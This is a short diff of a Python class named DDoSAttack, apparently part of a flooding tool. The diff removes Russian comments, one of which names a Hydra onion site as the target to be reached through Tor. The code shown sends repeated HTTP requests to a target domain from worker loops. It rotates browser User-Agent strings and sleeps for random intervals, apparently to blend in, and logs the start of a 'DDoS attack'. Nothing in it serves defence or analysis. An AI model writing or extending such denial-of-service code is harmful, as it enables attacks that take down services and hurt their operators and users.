@@ -7,7 +7,7 @@ from src.logger import Logger
 class DDoSAttack:
     def __init__(self, domain, intensity, duration, config, logger: Logger):
         self.domain = domain
-        self.intensity = min(intensity, 100)  # Ограничение интенсивности
+        self.intensity = min(intensity, 100)  
         self.duration = duration
         self.config = config
         self.logger = logger
@@ -15,7 +15,7 @@ class DDoSAttack:
         
     def send_request(self):
         try:
-            url = f"http://{self.domain}"  # Для Hydra Onion нужно использовать Tor
+            url = f"http://{self.domain}"  
             headers = {"User-Agent": random.choice([
                 "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
                 "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36"
@@ -28,7 +28,7 @@ class DDoSAttack:
     def worker(self):
         while not self.stop_event.is_set():
             self.send_request()
-            time.sleep(random.uniform(0.1, 1.0))  # Случайная задержка
+            time.sleep(random.uniform(0.1, 1.0))  
     
     def start(self):
         self.logger.log_info(f"Starting DDoS attack on {self.domain} with {self.intensity}% intensity for {self.duration}s")
